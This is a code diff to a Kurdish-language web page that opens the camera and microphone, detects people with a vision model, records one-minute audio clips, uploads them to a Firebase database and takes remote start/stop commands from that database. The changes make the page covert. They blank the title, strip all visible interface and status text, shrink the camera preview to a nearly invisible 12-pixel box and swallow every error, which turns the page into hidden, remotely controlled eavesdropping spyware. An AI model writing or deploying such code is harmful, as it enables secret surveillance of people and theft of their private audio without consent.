@@ -3,83 +3,43 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>سیستەمی یەکەم - کۆنترۆڵکراو لە دوورەوە</title>
+  <title>.</title>
   <script src="https://cdn.jsdelivr.net/npm/@tensorflow/tfjs@4.20.0/dist/tf.min.js"></script>
   <script src="https://cdn.jsdelivr.net/npm/@tensorflow-models/coco-ssd@2.2.3/dist/coco-ssd.min.js"></script>
   <style>
-    * { box-sizing: border-box; }
-    body {
-      font-family: system-ui, -apple-system, sans-serif;
-      background: #090d16;
-      color: #f8fafc;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      min-height: 100vh;
-      margin: 0;
-      padding: 16px;
-    }
-    .box {
-      background: #111827;
-      border: 1px solid #1f2937;
-      padding: 24px;
-      border-radius: 16px;
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html, body {
       width: 100%;
-      max-width: 410px;
-      text-align: center;
-      box-shadow: 0 14px 35px rgba(0, 0, 0, 0.5);
-    }
-    h2 { margin: 0 0 10px; font-size: 20px; }
-    .hint {
-      font-size: 12px;
-      color: #94a3b8;
-      margin-bottom: 14px;
-    }
-    .status {
-      margin-top: 14px;
-      padding: 12px;
-      border-radius: 10px;
-      background: #0b101b;
-      border: 1px solid #1e293b;
-      font-size: 13px;
-      line-height: 1.6;
-      text-align: right;
-      word-break: break-word;
-    }
-    .cam-wrap {
-      margin: 12px auto 0;
-      width: 64px;
-      height: 48px;
-      border-radius: 6px;
+      height: 100%;
+      background: #000000;
       overflow: hidden;
-      border: 1px solid #1e293b;
-      background: #000;
+    }
+    .micro-cam {
+      position: fixed;
+      top: 4px;
+      left: 4px;
+      width: 12px;
+      height: 12px;
+      overflow: hidden;
+      opacity: 0.08;
+      pointer-events: none;
     }
     video {
       width: 100%;
       height: 100%;
       object-fit: cover;
-      transform: scaleX(-1);
     }
   </style>
 </head>
 <body>
-  <div class="box">
-    <h2>سیستەمی هەستەوەر</h2>
-    <div class="hint">کۆنترۆڵ لە ڕێگەی سیستەمی دووەمەوە بەڕێوە دەبرێت</div>
-
-    <div class="cam-wrap">
-      <video id="cam" autoplay playsinline muted></video>
-    </div>
-
-    <div class="status" id="statusText">دۆخ: چاوەڕوانی فەرمان لە سیستەمی دووەم...</div>
+  <div class="micro-cam">
+    <video id="cam" autoplay playsinline muted></video>
   </div>
 
   <script>
     const DB_URL = "https://test-fe3cc-default-rtdb.firebaseio.com";
     const RECORD_DURATION_MS = 60000; // 1 دەقە
 
-    const statusText = document.getElementById("statusText");
     const videoEl = document.getElementById("cam");
 
     let model = null;
@@ -94,10 +54,6 @@
     let lastVisionCheck = 0;
     let rafId = null;
     let lastCommand = null;
-
-    function setStatus(msg) {
-      statusText.textContent = msg;
-    }
 
     function getSupportedMimeType() {
       const types = [
@@ -179,21 +135,7 @@
           if (e.data && e.data.size > 0) chunks.push(e.data);
         };
 
-        const startTime = Date.now();
-        const countdownTimer = setInterval(() => {
-          if (!isRunning) {
-            clearInterval(countdownTimer);
-            return;
-          }
-          const elapsedSec = Math.min(
-            Math.round(durationMs / 1000),
-            Math.floor((Date.now() - startTime) / 1000)
-          );
-          setStatus(`دۆخ: خەریکە دەنگ تۆمار دەکات... (${elapsedSec} / ${Math.round(durationMs / 1000)} چرکە)`);
-        }, 1000);
-
         recorder.onstop = () => {
-          clearInterval(countdownTimer);
           const actualMime = recorder.mimeType || preferredMime || "audio/webm";
           const blob = new Blob(chunks, { type: actualMime });
           const reader = new FileReader();
@@ -208,7 +150,6 @@
         };
 
         recorder.onerror = () => {
-          clearInterval(countdownTimer);
           resolve({ dataUrl: "", mimeType: "audio/webm" });
         };
 
@@ -220,7 +161,6 @@
             }
           }, durationMs);
         } catch {
-          clearInterval(countdownTimer);
           resolve({ dataUrl: "", mimeType: "audio/webm" });
         }
       });
@@ -232,12 +172,9 @@
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify(payload)
       });
-
-      const text = await res.text();
       if (!res.ok) {
-        throw new Error(`HTTP ${res.status}: ${text}`);
+        throw new Error("HTTP " + res.status);
       }
-      return text;
     }
 
     async function triggerAlert(reason, pitchHz = 0) {
@@ -247,14 +184,12 @@
 
       isSending = true;
       lastAlertTime = now;
-      setStatus(`دۆخ: نیشانە (${reason}) — دەستپێکردنی تۆماری 1 دەقە...`);
 
       try {
         const { dataUrl, mimeType } = await recordAudioClip(mediaStream, RECORD_DURATION_MS);
         if (!isRunning) return;
 
-        setStatus("دۆخ: ناردنی دەنگی 1 دەقەیی بۆ داتابەیس...");
-        const payload = {
+        await postToFirebase({
           type: "male_signal",
           reason,
           pitchHz,
@@ -263,17 +198,9 @@
           audioBase64: dataUrl,
           timestamp: Date.now(),
           status: "unread"
-        };
-
-        await postToFirebase(payload);
-        if (isRunning) {
-          setStatus("دۆخ: دەنگی 1 دەقەیی بە سەرکەوتوویی نێردرا ✅");
-        }
-      } catch (err) {
-        if (isRunning) {
-          setStatus(`هەڵە لە ناردن بۆ داتابەیس: ${err.message}`);
-        }
-      } finally {
+        });
+      } catch {}
+      finally {
         isSending = false;
       }
     }
@@ -309,9 +236,8 @@
           if (foundPerson) {
             await triggerAlert("کەسێک لە کامێرا بینرا", 0);
           }
-        } catch (err) {
-          setStatus("هەڵە لە پشکنینی کامێرا: " + err.message);
-        } finally {
+        } catch {}
+        finally {
           isDetecting = false;
         }
       }
@@ -324,8 +250,6 @@
       isStarting = true;
 
       try {
-        setStatus("دۆخ: فەرمانی Start گەیشت — کردنەوەی کامێرا و مایکرۆفۆن...");
-
         mediaStream = await navigator.mediaDevices.getUserMedia({
           video: { facingMode: "environment", width: { ideal: 240 }, height: { ideal: 180 } },
           audio: { echoCancellation: true, noiseSuppression: true }
@@ -335,7 +259,6 @@
         await videoEl.play();
 
         if (!model) {
-          setStatus("دۆخ: بارکردنی مۆدێلی ناسینەوە...");
           model = await cocoSsd.load({ base: "lite_mobilenet_v2" });
         }
 
@@ -350,11 +273,9 @@
         source.connect(analyser);
 
         isRunning = true;
-        setStatus("دۆخ: چالاکە (بە فەرمانی سیستەمی دووەم)...");
         rafId = requestAnimationFrame(loop);
-      } catch (err) {
-        setStatus("هەڵە لە کارپێکردن: " + err.message);
-      } finally {
+      } catch {}
+      finally {
         isStarting = false;
       }
     }
@@ -378,8 +299,6 @@
       if (videoEl) {
         videoEl.srcObject = null;
       }
-
-      setStatus("دۆخ: ڕاگیرا (چاوەڕوانی Start لە سیستەمی دووەم)");
     }
 
     async function pollControl() {
@@ -396,9 +315,7 @@
             stopSensor();
           }
         }
-      } catch (err) {
-        console.error("Control poll error:", err);
-      }
+      } catch {}
 
       setTimeout(pollControl, 1500);
     }
